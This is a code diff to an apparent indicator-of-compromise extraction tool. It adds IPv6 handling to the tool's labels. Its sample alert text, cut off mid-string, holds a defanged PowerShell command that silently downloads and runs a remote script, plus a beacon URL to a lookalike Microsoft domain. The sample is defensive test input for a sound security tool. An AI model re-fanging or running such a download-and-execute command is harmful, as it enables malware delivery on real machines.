@@ -1,8 +1,8 @@
 import { defangIndicator, describeIps, extractIocs } from "../lib/ioc.js";
 import { $, copyButton, copyText, download, empty, h, live, pill } from "../ui.js";
 
-const LABELS = { url: "URLs", domain: "Domains", ipv4: "IPv4 addresses", email: "Email addresses", sha256: "SHA-256", sha1: "SHA-1", md5: "MD5", cve: "CVEs" };
-const DEFANGABLE = new Set(["url", "domain", "ipv4", "email"]);
+const LABELS = { url: "URLs", domain: "Domains", ipv4: "IPv4 addresses", ipv6: "IPv6 addresses", email: "Email addresses", sha256: "SHA-256", sha1: "SHA-1", md5: "MD5", cve: "CVEs" };
+const DEFANGABLE = new Set(["url", "domain", "ipv4", "email"]); // IPv6 has no common defang form
 const SAMPLE = `[ALERT] Suspicious outbound connection - WKS-FIN-07
 powershell.exe -nop -w hidden -c "IEX (New-Object Net.WebClient).DownloadString('hxxp://185.220.101[.]4/stage.ps1')"
 Beacon: hxxps://cdn-msft-update[.]com/api/v2/check?id=88f1 every 60s
